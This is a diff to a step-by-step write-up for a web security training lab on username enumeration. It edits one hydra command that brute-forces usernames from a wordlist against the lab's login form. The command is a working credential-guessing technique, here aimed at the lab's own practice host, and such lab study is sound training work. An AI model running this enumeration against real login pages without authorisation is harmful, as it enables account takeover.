@@ -22,7 +22,7 @@
     
     3. Find out the username.
         ```sh
-        hydra -V -I -L usernames.txt -p meow uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=meow:Invalid username" 
+        hydra -V -I -L usernames.txt -p *invalid* uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=*invalid*:Invalid username" 
         ```
 
     4. Sumbit an invalid password, with the valid username.
